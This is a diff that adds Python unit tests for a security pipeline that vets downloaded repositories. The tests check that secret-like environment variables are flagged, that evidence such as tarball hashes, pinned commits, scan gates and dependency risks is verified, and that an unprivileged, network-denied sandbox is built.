+    def test_fails_when_environment_exposes_secret_like_keys(self):
+        env = minimal_env(self.base / "work")
+        env["GITHUB_TOKEN"] = "ghp_leak"
+        sandbox = FakeSandbox(self.sandbox_root, exit_codes=[0], env=env)
+        result = adapters.adapter_run_tests(self._ctx(sandbox))
+        self.assertFalse(result.passed)
+        self.assertIs(result.evidence["no_secrets"], False)
+        self.assertIn("GITHUB_TOKEN", result.evidence["secret_env_keys"])
+        self.assertNotIn("ghp_leak", json.dumps(result.evidence))
+        self.assertEqual(sandbox.calls, [])
+
+    def test_fails_when_sandbox_was_not_built(self):
+        ctx = make_ctx(
+            self.workdir,
+            evidence={"inspect": {"inventory": []}, "build_sandbox": {}},
+        )
+        result = adapters.adapter_run_tests(ctx)
+        self.assertFalse(result.passed)
+        self.assertEqual(result.condition, "No access to secrets")
+        self.assertIn("error", result.evidence)
+
+    def test_passes_without_allowlisted_tests(self):
+        sandbox = FakeSandbox(self.sandbox_root)
+        result = adapters.adapter_run_tests(
+            self._ctx(sandbox, inventory=[{"path": "src/app.py", "symlink": False}])
+        )
+        self.assertTrue(result.passed)
+        self.assertEqual(result.evidence["commands"], [])
+        self.assertEqual(result.evidence["results"], [])
+        self.assertEqual(sandbox.calls, [])
+
+
+class TestVerifyOutputsAdapter(unittest.TestCase):
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self._tmp.cleanup)
+        self.base = Path(self._tmp.name)
+        self.tarball = self.base / "tarball.tar.gz"
+        self.tarball.write_bytes(b"tarball-bytes")
+        self.sha = hashlib.sha256(b"tarball-bytes").hexdigest()
+
+    def _evidence(self):
+        return {
+            "phase_conditions": [
+                {
+                    "number": spec.number,
+                    "name": spec.name,
+                    "condition": spec.condition_to_advance,
+                    "passed": True,
+                }
+                for spec in PHASES[:8]
+            ],
+            "download": {
+                "commit": COMMIT,
+                "tarball_sha256": self.sha,
+                "tarball_path": str(self.tarball),
+                "root": str(self.base / "repo"),
+            },
+            "inspect": {"no_execution": True, "file_count": 2, "inventory": []},
+            "scan": {
+                "analysis_completed": True,
+                "scanners": [
+                    {
+                        "name": "semgrep",
+                        "available": True,
+                        "ok": True,
+                        "findings": 0,
+                        "summary": "clean",
+                    }
+                ],
+                "gate": {"allow": True, "reasons": ["clean"]},
+            },
+            "dependency_review": {
+                "manifests": ["requirements.txt"],
+                "declared": [],
+                "risks": [],
+                "blocking": [],
+                "assessed": True,
+            },
+            "build_sandbox": {"unprivileged": True, "network": "denied"},
+            "run_tests": {
+                "commands": [{"argv": [sys.executable, "-m", "unittest"]}],
+                "results": [
+                    {
+                        "argv": [sys.executable, "-m", "unittest"],
+                        "exit_code": 0,
+                        "timed_out": False,
+                    }
+                ],
+                "no_secrets": True,
+                "passed_tests": True,
+            },
+        }
+
+    def _run(self, evidence=None):
+        ctx = make_ctx(self.base, evidence=evidence or self._evidence())
+        return adapters.adapter_verify_outputs(ctx)
+
+    def _failed_checks(self, result):
+        return {
+            check["name"] for check in result.evidence["checks"] if not check["ok"]
+        }
+
+    def test_verifies_full_evidence_and_returns_final_verdict(self):
+        result = self._run()
+        self.assertTrue(result.passed)
+        self.assertEqual(result.number, 9)
+        self.assertEqual(result.name, "verify results")
+        self.assertEqual(result.condition, "Evidence verified")
+        self.assertEqual(result.evidence["verdict"], "Evidence verified")
+        self.assertIs(result.evidence["ok"], True)
+        self.assertEqual(result.evidence["checks_failed"], [])
+        self.assertEqual(len(result.evidence["conditions"]), 9)
+        self.assertEqual(
+            [c["condition"] for c in result.evidence["conditions"]],
+            [spec.condition_to_advance for spec in PHASES],
+        )
+        json.dumps(result.evidence)
+
+    def test_denies_when_gate_denied(self):
+        evidence = self._evidence()
+        evidence["scan"]["gate"] = {"allow": False, "reasons": ["secret"]}
+        result = self._run(evidence)
+        self.assertFalse(result.passed)
+        self.assertEqual(result.condition, "Evidence verified")
+        self.assertEqual(result.evidence["verdict"], "Evidence not verified")
+        self.assertIn("gate_decision", self._failed_checks(result))
+
+    def test_denies_when_tarball_was_tampered(self):
+        evidence = self._evidence()
+        self.tarball.write_bytes(b"tampered")
+        result = self._run(evidence)
+        self.assertFalse(result.passed)
+        self.assertIn("tarball_integrity", self._failed_checks(result))
+
+    def test_denies_when_phase_conditions_are_incomplete(self):
+        evidence = self._evidence()
+        evidence["phase_conditions"] = evidence["phase_conditions"][:-1]
+        result = self._run(evidence)
+        self.assertFalse(result.passed)
+        self.assertIn("phase_conditions", self._failed_checks(result))
+
+    def test_denies_when_tests_failed(self):
+        evidence = self._evidence()
+        evidence["run_tests"]["results"][0]["exit_code"] = 1
+        result = self._run(evidence)
+        self.assertFalse(result.passed)
+        self.assertIn("tests", self._failed_checks(result))
+
+    def test_denies_when_dependency_risks_are_blocking(self):
+        evidence = self._evidence()
+        evidence["dependency_review"]["blocking"] = [{"kind": "install_script"}]
+        result = self._run(evidence)
+        self.assertFalse(result.passed)
+        self.assertIn("dependency_review", self._failed_checks(result))
+
+    def test_denies_when_commit_does_not_match_candidate(self):
+        evidence = self._evidence()
+        evidence["download"]["commit"] = "c" * 40
+        result = self._run(evidence)
+        self.assertFalse(result.passed)
+        self.assertIn("commit_pinned", self._failed_checks(result))
+
+
+@unittest.skipUnless(
+    Path("/usr/bin/sandbox-exec").exists(), "macOS Seatbelt sandbox-exec unavailable"
+)
+class TestBuildSandboxAdapter(unittest.TestCase):
+    def test_builds_unprivileged_sandbox_outside_workdir(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            src = write_tree(Path(tmp) / "repo", {"README.md": "hello\n"})
+            workdir = Path(tmp) / "workdir"
+            workdir.mkdir()
+            ctx = make_ctx(workdir, evidence={"download": {"root": str(src)}})
+            result = adapters.adapter_build_sandbox(ctx)
+            sandbox = result.evidence.get("sandbox")
+            if sandbox is not None:
+                self.addCleanup(sandbox.destroy)
+            self.assertTrue(result.passed, msg=result.evidence)
+            self.assertEqual(result.number, 7)
+            self.assertEqual(result.name, "build sandbox")
+            self.assertEqual(result.condition, "Unprivileged")
+            self.assertIs(result.evidence["unprivileged"], True)
+            self.assertEqual(result.evidence["network"], "denied")
+            self.assertEqual(result.evidence["uid"], os.geteuid())
+            self.assertEqual(
+                set(result.evidence["limits"]),
+                {"cpu_seconds", "address_space_bytes", "file_size_bytes", "wall_seconds"},
+            )
+            scratch = Path(result.evidence["scratch"])
+            self.assertTrue(scratch.is_dir())
+            self.assertNotIn(workdir.resolve(), scratch.parents)
+            self.assertTrue(Path(result.evidence["profile_path"]).is_file())
+
+    def test_fails_without_downloaded_root(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            ctx = make_ctx(Path(tmp), evidence={})
+            result = adapters.adapter_build_sandbox(ctx)
+            self.assertFalse(result.passed)
+            self.assertEqual(result.condition, "Unprivileged")
+            self.assertIn("error", result.evidence)
+
+
+if __name__ == "__main__":
+    unittest.main()
